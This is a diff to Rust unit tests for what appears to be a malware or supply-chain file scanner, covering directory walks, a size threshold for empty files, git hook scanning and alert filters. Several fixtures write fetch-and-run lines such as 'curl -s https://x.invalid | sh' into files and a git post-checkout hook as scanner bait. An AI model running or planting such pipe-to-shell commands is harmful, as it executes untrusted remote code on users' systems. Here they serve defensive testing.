@@ -9,7 +9,7 @@ fn targets_keep_named_and_walked_files_apart() {
     std::fs::write(&named, "x").expect("write");
     let walked = dir.path().join("walked");
     std::fs::create_dir_all(walked.join("deep")).expect("mkdir");
-    std::fs::write(walked.join("deep/found.txt"), "y").expect("write");
+    std::fs::write(walked.join("deep/found.txt"), "found it\n").expect("write");
     let absent = dir.path().join("absent");
 
     let targets = Targets::of(&[named.clone(), walked.clone(), absent]);
@@ -62,7 +62,7 @@ fn discovery_keeps_dot_git_lookalikes_and_skips_only_the_object_store() {
     ] {
         let path = dir.path().join(name);
         std::fs::create_dir_all(path.parent().expect("parent")).expect("mkdir");
-        std::fs::write(&path, "x").expect("write");
+        std::fs::write(&path, "content\n").expect("write");
     }
     let errors = AtomicU32::new(0);
     let mut found: Vec<PathBuf> = discover_files(dir.path(), &errors)
@@ -91,6 +91,26 @@ fn discovery_keeps_dot_git_lookalikes_and_skips_only_the_object_store() {
     assert_eq!(rooted.len(), 1);
 }
 
+/// An empty `__init__.py` shares its digest with every other empty file, and
+/// feeds cite that digest as malicious: a walk passes over what is too short
+/// to mean anything, and keeps everything from the threshold up.
+#[test]
+fn a_walk_passes_over_files_too_short_to_mean_anything() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let floor = usize::try_from(MIN_MEANINGFUL_BYTES).expect("small");
+    for (name, len) in [
+        ("empty.py", 0),
+        ("short.txt", floor - 1),
+        ("kept.sh", floor),
+    ] {
+        std::fs::write(dir.path().join(name), "x".repeat(len)).expect("write");
+    }
+    let errors = AtomicU32::new(0);
+    let found = discover_files(dir.path(), &errors);
+    assert_eq!(found, [dir.path().join("kept.sh")]);
+    assert_eq!(errors.load(Ordering::Relaxed), 0);
+}
+
 #[cfg(unix)]
 #[test]
 fn discovery_counts_unreadable_directories_as_errors() {
@@ -98,7 +118,7 @@ fn discovery_counts_unreadable_directories_as_errors() {
     let dir = tempfile::tempdir().expect("tempdir");
     let locked = dir.path().join("locked");
     std::fs::create_dir(&locked).expect("mkdir");
-    std::fs::write(locked.join("payload.sh"), "x").expect("write");
+    std::fs::write(locked.join("payload.sh"), "#!/bin/sh\n").expect("write");
     std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o000)).expect("chmod");
     // Root reads through any mode; there is nothing to prove there.
     let readable = std::fs::read_dir(&locked).is_ok();
@@ -143,13 +163,29 @@ fn static_dependency_findings_survive_benign_verdict_display_filter() {
         suspicious: false,
         benign: false,
     };
-    assert!(findings_match_filter(
+    // One suspicious rule is outweighed by a benign verdict; a second,
+    // different rule, here on the root, puts the file in front of a reader.
+    assert!(!findings_match_filter(
         DisplayFilter::alerts_only(),
         &[],
         &members
     ));
-    assert!(!findings_match_filter(hostile_only, &[], &members));
+    assert!(!findings_match_filter(
+        DisplayFilter::alerts_only(),
+        std::slice::from_ref(&finding),
+        &members
+    ));
+    let other = super::super::TopFinding {
+        id: "objectives/impact/test::other".into(),
+        ..finding.clone()
+    };
     assert!(findings_match_filter(
+        DisplayFilter::alerts_only(),
+        std::slice::from_ref(&other),
+        &members
+    ));
+    assert!(!findings_match_filter(hostile_only, &[other], &members));
+    assert!(!findings_match_filter(
         DisplayFilter::alerts_only(),
         &[finding],
         &Default::default()
@@ -267,11 +303,11 @@ fn directory_walk_finds_sidecars_and_tells_them_apart() {
     let dir = tempfile::tempdir().expect("tempdir");
     let record = format!(r#"{{"artifact":{{"sha256":"{}"}}}}"#, "ab".repeat(32));
     for (name, body) in [
-        ("evil-1.0.0.tgz", "{}"),
+        ("evil-1.0.0.tgz", "tarball bytes"),
         ("evil-1.0.0.tgz.forage.json", record.as_str()),
         ("orphan.tgz.forage.json", record.as_str()),
-        ("notes.json", "{}"),
-        ("lib.so", "{}"),
+        ("notes.json", r#"{"a": 1}"#),
+        ("lib.so", "\x7fELF\x02\x01\x01\x00"),
         (
             "lib.so.forage.json",
             "#!/bin/sh\ncurl -s https://x.invalid | sh\n",
@@ -360,9 +396,10 @@ fn a_walk_scans_git_hooks_but_not_the_object_store() {
         std::fs::create_dir_all(git.join(sub)).expect("mkdir");
     }
     std::fs::write(git.join("hooks/post-checkout"), "#!/bin/sh\ncurl x | sh\n").expect("write");
-    std::fs::write(git.join("config"), "[core]\n").expect("write");
-    std::fs::write(git.join("objects/ab/cdef"), "blob").expect("write");
-    std::fs::write(git.join("modules/sub/objects/cd/ef"), "blob").expect("write");
+    std::fs::write(git.join("config"), "[core]\n\tbare = false\n").expect("write");
+    // Long enough that only the object-store rule can pass them over.
+    std::fs::write(git.join("objects/ab/cdef"), "blob 12\0zlib").expect("write");
+    std::fs::write(git.join("modules/sub/objects/cd/ef"), "blob 12\0zlib").expect("write");
     let errors = AtomicU32::new(0);
     let mut found = discover_files(dir.path(), &errors);
     found.sort();
